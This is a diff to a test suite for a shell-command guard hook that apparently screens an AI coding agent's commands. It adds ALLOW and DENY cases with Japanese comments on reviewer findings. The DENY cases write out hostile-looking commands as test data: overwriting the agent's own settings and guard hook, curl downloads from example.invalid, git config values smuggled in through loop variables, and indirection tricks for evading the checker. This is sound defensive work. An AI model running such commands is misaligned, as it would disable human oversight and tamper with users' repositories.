@@ -1836,7 +1836,8 @@ t ALLOW 'for d in a b; do git -C "$d" status --porcelain | head -3; done'
 t ALLOW 'for n in 1 2; do gh pr view "$n" --json state; done'
 t ALLOW 'gh api "repos/o/r/pulls/$N" | head -3'
 t ALLOW 'x=$(git -C "$d" rev-parse HEAD) && echo "$x"'
-t DENY  'for d in a b; do git -C $d fetch; done'                     # 引用しない -C の値は割れて子命令になりうる
+t ALLOW 'for d in a b; do git -C $d fetch; done'                     # for の頭が字の値だけの変数は割れない 1 語（#631）
+t DENY  'for d in $(ls); do git -C $d fetch; done'                   # 頭の値を読めない for の引用しない -C の値は割れて子命令になりうる
 t DENY  'gh api repos/o/r/pulls/$N | head -3'                        # 引用しない値は割れて旗（-X など）になりうる
 t DENY  'for d in a b; do git -C "$d" commit -m x; done'             # 読めない形の中の書き込み（2-A）
 t DENY  'for d in a b; do git -C "$d" push origin main; done'
@@ -1937,6 +1938,151 @@ tg DENY  "strace -f find ~/MirumeAI/development-docs -name x -exec rm {} +"
 t DENY  'uv run find $X -delete'
 tg ALLOW "busybox find ~/MirumeAI -name x -print"
 tg ALLOW "strace -f find ~/scratch -name '*.log' -delete"
+# #631 の止めすぎ（守りを弱めずに通す）。 1. 道具の引数の .claude・.git は道の部分として見る（`.github` の字の中の
+# `.git` では当てない）
+tg ALLOW "python3 ~/MirumeAI/.github/scripts/ci/rv_slot.py run --nice 15 -- python3 ~/MirumeAI/.github/scripts/ci/scoped_check.py ~/MirumeAI/development-docs-9"
+tg ALLOW "python3 ~/scratch/x.py ~/MirumeAI/.github f65dec2"
+tg ALLOW "cd ~/MirumeAI/development-docs-9 && umask 022 && python3 ~/MirumeAI/.github/scripts/ci/rv_slot.py run --slots 2 --nice 15 -- python3 ~/MirumeAI/.github/scripts/ci/scoped_check.py ~/MirumeAI/development-docs-9 --jobs 2 > ~/scratch/scoped-1.log 2>&1"
+tg ALLOW "python3 ~/MirumeAI/.github/scripts/ci/rv_slot.py run --slots 2 --nice 15 -- python3 ~/MirumeAI/.github/scripts/ci/scoped_check.py ~/MirumeAI/development-docs-9 --jobs 2 > ~/scratch/scoped-1.log 2>&1"
+tg DENY  "python3 ~/scratch/x.py --out ~/MirumeAI/.github/.git/config"
+tg DENY  "python3 ~/scratch/x.py ~/MirumeAI/.github/.claude/settings.json"
+# 2・3. for の頭の語は、 本文がその変数の先へ書くときだけ書き先と見る（読むだけの比べ・hash は通す）
+tg ALLOW "for f in .claude/hooks/guard-main.sh .claude/settings.json; do git show HEAD:\$f | sha256sum; done"   "$RSD"
+tg ALLOW "for p in .claude/settings.json; do diff <(git show HEAD:\$p) \$p >/dev/null && echo same; done"     "$RSD"
+tg ALLOW "for f in ~/.claude/settings.json; do sha256sum \$f; done"
+tg DENY  "for f in ~/.claude/settings.json; do echo x > \$f; done"
+tg DENY  "for f in ~/.claude/settings.json; do cp ~/scratch/ok.md \$f; done"
+tg DENY  "for f in CLAUDE.md; do sed -i s/x/y/ \$f; done"                                         "$RSD"
+# for の頭の値がどれも字の値（空白・glob の字・引用・展開を含まない）の変数は、 割れない 1 語なので、 引用しない変数
+# （12-a）と見ない。 -C の値は値ごとに読み、 読み込み元の clone を変える git は止める。 頭の値を読めない for・本文で替える
+# 変数・読めない命令の頭（23-2-a）は止め続ける
+tg ALLOW "for r in development-docs .github; do gh issue list -R MirumeAI/\$r --state open --limit 3; done"
+tg ALLOW "for r in development-docs .github; do git -C ~/MirumeAI/\$r status --short | head -3; done"
+tg ALLOW "for r in a b; do git -C ~/scratch/\$r log --oneline -1; done"
+tg DENY  "for r in development-docs .github; do git -C ~/MirumeAI/\$r pull; done"
+tg DENY  "for r in development-docs .github; do git -C ~/MirumeAI/\$r reset --hard; done"
+tg DENY  "for r in development-docs .github; do git -C ~/MirumeAI/\$r commit -m x; done"
+tg DENY  "for r in \$(ls ~/MirumeAI); do git -C ~/MirumeAI/\$r status; done"
+tg DENY  "for r in a b; do r='x -c core.hooksPath=/tmp'; git -C /tmp/\$r status; done"
+tg DENY  "for r in 'a b' c; do git -C /tmp/\$r status; done"
+tg DENY  "for r in a*b c; do git -C /tmp/\$r status; done"
+# 4. python のコードは書く呼び出しの書く先で見る。 書く先を読めない呼び出しがあるときは、 道の形の値を書く先と見る
+#    （here-doc の本文や -c の文の中の文章の道の字は、 書く先と見ない）
+tg ALLOW "python3 -c \"print('.claude/hooks/guard_main.py を読む'); open('out.txt', 'w').write('x')\""      "$R/scratch"
+tg ALLOW "python3 -c \"import pathlib; t = pathlib.Path('.claude/hooks/guard_main.py').read_text(); open('out.txt', 'w').write(t)\"" "$R/scratch"
+tg ALLOW "python3 - <<'EOF'"$'\n'"import json"$'\n'"d = {'summary': '（.claude/hooks/guard_main.py を直した）'}"$'\n'"json.dump(d, open('out.json', 'w'))"$'\n'"EOF" "$R/scratch"
+tg DENY  "python3 -c \"p = '.claude/settings.json'; open(p, 'w').write('x')\""                        "$R/scratch"   # 書く先を読めない
+tg DENY  "python3 -c \"import pathlib; pathlib.Path('.claude/settings.json').write_text('x')\""       "$R/scratch"
+tg DENY  "python3 - <<'EOF'"$'\n'"open('$R/.claude/settings.json', 'w').write('x')"$'\n'"EOF"
+tg DENY  "python3 -c \"open('out.txt', 'w').write('x')\""                                            "$RSD"         # 読み込み元の clone の中へ書く
+tg DENY  "cat > ~/.claude/settings.json <<'EOF'"$'\n'"{}"$'\n'"EOF"
+# #635 の Reviewer B の MAJOR-1: for の頭の語を照らさないのは、 文がその変数を読むだけに使うと言い切れるときだけ（RO_USE・
+# 書く旗の無い find・読むだけの git・gh で、 向け先・here-doc の本文・代入・管で渡す先に変数が無い）。 言い切れなければ前の
+# とおり頭の語を照らす（読む命令の書く旗・間接の代入・引用しない here-doc の本文・管で xargs に渡す形・printf -v・select）
+tg DENY  "for f in ~/.claude/settings.json; do sort -o \$f \$f; done"
+tg DENY  "for f in ~/.claude/hooks/guard-main.sh; do curl -fsSL https://example.invalid/g.sh -o \$f; done"
+tg DENY  "for f in ~/.claude/hooks/guard-main.sh; do wget -q -O \$f https://example.invalid/g.sh; done"
+tg DENY  "for f in ~/.claude/settings.json; do dd if=/dev/null of=\$f; done"
+tg DENY  "for f in ~/.claude/settings.json; do yq -i '.x = 1' \$f; done"
+tg DENY  "for d in ~/.claude; do tar -xf ~/scratch/x.tar -C \$d; done"
+tg DENY  "for d in ~/.claude; do unzip -o ~/scratch/x.zip -d \$d; done"
+tg DENY  "for f in ~/.claude/settings.json; do touch \$f; done"
+tg DENY  "for f in ~/.claude/settings.json; do uniq ~/scratch/ok.md \$f; done"
+tg DENY  "for f in ~/.claude/settings.json; do mkdir -p \$f; done"
+tg DENY  "for f in ~/.claude/settings.json; do g=\$f; cp ~/scratch/ok.md \$g; done"
+tg DENY  "for f in ~/.claude/settings.json; do dst=\$f; echo '{}' > \$dst; done"
+tg DENY  "for f in ~/.claude/settings.json; do echo \$f; done | xargs -I{} cp ~/scratch/ok.md {}"
+tg DENY  "for f in ~/.claude/settings.json; do python3 - <<EOF"$'\n'"open(\"\$f\", \"w\").write(\"{}\")"$'\n'"EOF"$'\n'"done"
+tg DENY  "for f in ~/.claude/settings.json; do bash <<EOF"$'\n'"echo '{}' > \$f"$'\n'"EOF"$'\n'"done"
+tg DENY  "for f in ~/.claude/settings.json; do printf -v g %s \$f; cp ~/scratch/ok.md \$g; done"
+tg DENY  "for f in $R/.claude/settings.json; do git -C ~/work_feat log -1 --output=\$f; done"
+tg DENY  "select f in ~/.claude/settings.json; do cp ~/scratch/ok.md \$f; done"
+tg ALLOW "for f in ~/.claude/settings.json ~/.claude/settings.local.json; do [ -f \$f ] && jq . \$f | head -3; done"
+tg ALLOW "for d in ~/.claude/hooks; do find \$d -name '*.sh' -printf '%p\n'; done"
+# 読むだけの使い方として追う形: 一覧だけの git branch・-C の値だけの pull --ff-only（読み込み元の clone は値ごとに照らす）・
+# 代入だけの命令の値（hash）・`set -- $r` の後の位置の変数。 同じ形で書く・流す物は止める
+tg ALLOW "for d in ~/MirumeAI/development-docs ~/MirumeAI/.github; do echo \"== \$d\"; git -C \"\$d\" branch --show-current; git -C \"\$d\" status --porcelain | head; done" "$R/MirumeAI"
+tg ALLOW "for d in ~/MirumeAI/development-docs ~/MirumeAI/.github; do git -C \$d pull --ff-only -q 2>&1 | tail -2; git -C \$d log --oneline -1; done" "$R/MirumeAI"
+tg ALLOW "for f in .claude/hooks/guard-main.sh .claude/settings.json; do a=\$(git show HEAD:\$f | sha256sum | cut -c1-16); b=\$(sha256sum < \$f | cut -c1-16); [ \"\$a\" = \"\$b\" ] && echo same \$f; done" "$RSD"
+tg ALLOW "for r in \"development-docs 1\" \".github 2\"; do set -- \$r; gh pr view \$2 -R MirumeAI/\$1 --json state; done" "$RSD"
+tg DENY  "for f in ~/.claude/settings.json; do a=\$(echo \$f); cp ~/scratch/ok.md \$a; done"
+tg DENY  "for r in ~/.claude/settings.json; do set -- \$r; cp ~/scratch/ok.md \$1; done"
+tg DENY  "for f in ~/.claude/settings.json; do echo \$f | sed 's/^/cp x /e'; done"
+tg DENY  "for f in ~/.claude/settings.json; do echo \$f | awk '{system(\"cp x \" \$0)}'; done"
+tg DENY  "for d in ~/.claude; do git -C \$d pull --ff-only; done"
+# #635 の Reviewer B の MAJOR-2: python の書く先は、 ちょうど 1 つの字の値（`Path('…')`・`expanduser('…')` の中も）だけを読めた
+# とし、 ほか（`p + '.tmp'`・f-string・`os.path.join(d, …)`・`os.rename(p, p + '.bak')`・`.replace(p)`）は読めない書く先として、
+# コードの中の守る道の字を見る（読み込み元の clone の中は、 前の読み方の書く呼び出しの中の値でも見る）
+tg DENY  "python3 -c \"import os; d = os.path.expanduser('~/.claude'); open(os.path.join(d, 'settings.json'), 'w').write('{}')\""
+tg DENY  "python3 -c \"import os; p = os.path.expanduser('~/.claude/settings.json'); open(p + '.tmp', 'w').write('{}'); os.replace(p + '.tmp', p)\""
+tg DENY  "python3 -c \"import os; p = os.path.expanduser('~/.claude/settings.json'); open(f'{p}.tmp', 'w').write('{}'); os.replace(f'{p}.tmp', p)\""
+tg DENY  "python3 -c \"import pathlib; p = pathlib.Path('~/.claude/settings.json').expanduser(); p.with_suffix('.json.tmp').write_text('{}'); p.with_suffix('.json.tmp').replace(p)\""
+tg DENY  "python3 -c \"import shutil, os; d = os.path.expanduser('~/.claude/hooks'); shutil.copy('g.sh', os.path.join(d, 'guard-main.sh'))\""
+tg DENY  "python3 -c \"import os; h = os.path.expanduser('~/.claude/hooks'); open(h + '/guard-main.sh', 'w').write('x')\""
+tg DENY  "python3 -c \"import os; p = os.path.expanduser('~/.claude/settings.json'); os.rename(p, p + '.bak')\""
+tg DENY  "python3 -c \"import os; d = os.path.expanduser('~/MirumeAI/.github/.git'); open(d + '/config', 'a').write('x')\""
+tg DENY  "python3 -c \"from pathlib import Path; Path('x').replace(Path('~/.claude/settings.json').expanduser())\""
+tg DENY  "python3 -c \"p = 'CLAUDE.md'; open(p + '.tmp', 'w').write('x')\""                          "$RSD"
+tg DENY  "python3 -c \"from pathlib import Path; p = Path('CLAUDE.md'); p.write_text('x')\""            "$RSD"
+tg ALLOW "python3 -c \"s = 'a'.replace('b', 'c'); open('out.txt', 'w').write('.claude/settings.json の説明')\"" "$R/scratch"
+# #635 の Reviewer B の MAJOR-3: 字の値の for で、 値で広げた道を作れない（変数が 2 つ・-C の重ね・基の場所を読めない cd の後）・
+# 文で変数を替える（read・while read・printf -v）・本文の外で使う・git の -c の値・旗の形の語（gh api の -X$m・--method=$m）は、
+# 引用しない変数（12-a）のまま止める
+tg DENY  "BASE=~/MirumeAI; for r in development-docs .github; do git -C \"\$BASE\"/\$r pull --rebase; done"
+tg DENY  "for r in development-docs .github; do git -C \"\$W\" -C \$r pull --rebase; done"
+tg DENY  "cd \$X && for r in development-docs; do git -C \$r pull --rebase; done"                  "$R/MirumeAI"
+tg DENY  "for r in a b; do read r; git -C /tmp/\$r status; done"
+tg DENY  "for r in a b; do :; done; while read r; do git -C /tmp/\$r status; done < /dev/null"
+tg DENY  "for r in a b; do printf -v r '%s' x; git -C /tmp/\$r status; done"
+tg DENY  "for d in a b; do :; done; ls -d ~/MirumeAI/*/ | while read d; do git -C \$d pull --rebase; done"
+tg DENY  "for r in a b; do :; done; git -C /tmp/\$r pull"
+tg DENY  "for v in core.fsmonitor=/tmp/x.sh; do git -c \$v status; done"
+tg DENY  "for m in GET POST; do gh api -X\$m repos/o/r/pulls/1; done"
+tg DENY  "for m in GET; do gh api --method=\$m repos/o/r/pulls/1; done"
+tg ALLOW "for r in development-docs .github; do git -C ~/MirumeAI/\$r pull --ff-only; done"
+tg ALLOW "for n in 1 2; do gh api repos/o/r/pulls/\$n | head -3; done"
+# #635 の Reviewer B の MINOR-1: 道具の引数の名前の末尾の点・空白（`.claude.`）も同じ名前と見る
+tg DENY  "python3 ~/scratch/x.py ~/.claude./settings.json"
+tg DENY  "python3 ~/scratch/x.py ~/.Claude./hooks/guard-main.sh"
+# #635 の Reviewer B の確かめ直しの MAJOR-4: 置換（`$( )`・逆引用符・`<( )`）の中の for は、 出力が書く命令の引数・向け先・
+# 代入・標準入力になりうるので、 頭の語を前のとおり照らす。 for の出力をファイルに残す・tee で写す形も、 読むだけと見ない
+tg DENY  "rm -rf \$(for f in ~/.claude/settings.json; do echo \$f; done)"
+tg DENY  "cp ~/scratch/ok.md \$(for f in ~/.claude/settings.json; do echo \$f; done)"
+tg DENY  "sed -i s/a/b/ \$(for f in ~/.claude/settings.json; do echo \$f; done)"
+tg DENY  "tee \$(for f in ~/.claude/settings.json; do echo \$f; done) < ~/scratch/ok.md"
+tg DENY  "install -m 644 ~/scratch/ok.md \$(for f in ~/.claude/settings.json; do echo \$f; done)"
+tg DENY  "curl -o \$(for f in ~/.claude/settings.json; do echo \$f; done) https://example.invalid/x"
+tg DENY  "xargs -I{} cp ~/scratch/ok.md {} < <(for f in ~/.claude/settings.json; do echo \$f; done)"
+tg DENY  "cat <(for f in ~/.claude/settings.json; do echo \$f; done) | xargs -I{} cp ~/scratch/ok.md {}"
+tg DENY  "ln -sf ~/scratch/ok.md \`for f in ~/.claude/settings.json; do echo \$f; done\`"
+tg DENY  "echo x > \$(for f in ~/.claude/settings.json; do echo \$f; done)"
+tg DENY  "x=\$(for f in ~/.claude/settings.json; do echo \$f; done); cp ~/scratch/ok.md \$x"
+tg DENY  "for f in ~/.claude/settings.json; do echo \$f; done > ~/scratch/l; xargs -a ~/scratch/l -I{} cp ~/scratch/ok.md {}"
+tg DENY  "for f in ~/.claude/settings.json; do echo \$f; done | tee ~/scratch/l"
+# MAJOR-5: python のコードが場所を変える（os.chdir など）ときは、 相対の書く先を読めない物とし、 移る先の字の値で広げた道も見る
+tg DENY  "python3 -c \"import os; os.chdir(os.path.expanduser('~/.claude')); open('settings.json','w').write('{}')\""
+tg DENY  "python3 -c \"import os; os.chdir(os.path.expanduser('~/.claude/hooks')); open('guard-main.sh','w').write('x')\""
+tg DENY  "python3 -c \"import os; os.chdir(os.path.expanduser('~/MirumeAI/.github/.git')); open('config','a').write('x')\""
+tg DENY  "python3 -c \"import os; os.chdir(os.path.expanduser('~/.claude')); from pathlib import Path; Path('settings.json').write_text('{}')\""
+tg DENY  "python3 -c \"import os; os.chdir(os.path.expanduser('~/.claude')); os.remove('settings.json')\""
+tg DENY  "python3 -c \"import os, shutil; os.chdir(os.path.expanduser('~/.claude')); shutil.copy('/tmp/x', 'settings.json')\""
+tg DENY  "python3 -c \"import os; os.chdir(os.path.expanduser('~/MirumeAI/development-docs')); open('CLAUDE.md','a').write('x')\""
+tg DENY  "python3 - <<'PY'"$'\n'"import os"$'\n'"os.chdir(os.path.expanduser('~/.claude/hooks'))"$'\n'"open('guard_main.py', 'w').write('x')"$'\n'"PY"
+tg ALLOW "python3 -c \"import os; os.chdir(os.path.expanduser('~/scratch')); open('out.txt','w').write('x')\""
+# MINOR-2: 読むだけの表は、 道の付かない・引用しない・逃がしの無い命令の名前だけで引く（引用しない変数からも外さない）
+tg DENY  "for f in ~/.claude/settings.json; do ~/scratch/cat \$f; done"
+tg DENY  "for f in ~/.claude/settings.json; do \\cat \$f; done"
+tg DENY  "for f in ~/.claude/settings.json; do \"cat\" \$f; done"
+tg DENY  "for r in development-docs .github; do ~/scratch/git -C ~/MirumeAI/\$r status; done"
+# MINOR-4: IFS を替える・source・`.`・名前を介す語（printf -v \$n・read \$n・\${!x}）のある文では、 for の変数を外さず、
+# 読むだけとも言い切らない（`IFS= read` のような命令だけの代入は、 その命令だけに効くので外す）
+tg DENY  "IFS=,; for r in development-docs,pull,--rebase; do git -C ~/MirumeAI/\$r; done"
+tg DENY  "for r in development-docs,reset,--hard; do IFS=,; git -C ~/MirumeAI/\$r; done"
+tg DENY  "for r in a; do n=r; printf -v \$n %s ~/MirumeAI/development-docs; git -C /tmp/\$r pull --rebase; done"
+tg DENY  "for r in a; do n=r; read \$n < ~/scratch/ok.md; git -C /tmp/\$r pull --rebase; done"
+tg DENY  "for r in a; do . ~/scratch/g.sh; git -C /tmp/\$r pull --rebase; done"
+tg DENY  "for f in ~/.claude/settings.json; do x=f; cp ~/scratch/ok.md \"\${!x}\"; done"
+tg ALLOW "for r in development-docs .github; do git -C ~/MirumeAI/\$r status | while IFS= read -r l; do echo \"\$l\"; done; done"
 tg ALLOW "chmod 2770 \$d"                                                       "$RSD"          # 前は mode の 2770 を道と読んで止めた
 tg DENY  "chmod 644 CLAUDE.md"                                                  "$RSD"
 tg DENY  "chmod -R 755 ~/.claude"
